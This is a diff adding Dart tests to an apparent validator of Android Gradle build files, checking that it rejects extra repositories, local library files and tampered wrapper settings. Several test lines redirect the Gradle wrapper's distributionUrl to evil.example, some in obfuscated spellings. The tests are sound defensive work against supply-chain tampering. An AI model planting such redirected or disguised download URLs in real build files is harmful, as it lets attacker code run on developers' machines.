@@ -243,6 +243,19 @@ void main() {
     }
   });
 
+  test('refuses the longer way to name a place or a library', () {
+    for (final other in [
+      'project.getRepositories().maven { setUrl("https://jitpack.io") }',
+      'project.getDependencies().add("implementation", files("libs/x.aar"))',
+    ]) {
+      expect(
+        withChange(appGradle, 'dependencies {', '$other\ndependencies {'),
+        contains(contains('under its own block')),
+        reason: other,
+      );
+    }
+  });
+
   test('refuses another place to download from', () {
     for (final path in [gradleSettings, rootGradle]) {
       for (final other in [
@@ -276,6 +289,25 @@ void main() {
         reason: to,
       );
     }
+    // Java takes the last one, however it is written.
+    for (final line in [
+      r'distributionUrl=https\://evil.example/g.zip',
+      r'distributionUrl = https\://evil.example/g.zip',
+      r'distributionUrl:https\://evil.example/g.zip',
+      r'distributionUrl https\://evil.example/g.zip',
+      r'distribution\u0055rl=https\://evil.example/g.zip',
+      'systemProp.a=b',
+    ]) {
+      expect(
+        withChange(gradleWrapper, 'retries=0\n', 'retries=0\n$line\n'),
+        contains(contains('one line')),
+        reason: line,
+      );
+    }
+    expect(
+      withChange(gradleWrapper, 'retries=0\n', 'retries=0\\\n'),
+      contains(contains('one line')),
+    );
     expect(
       withChange(gradleWrapper, 'Sum=a3c4ba4a', 'Sum=b3c4ba4a'),
       contains(contains('checksum')),
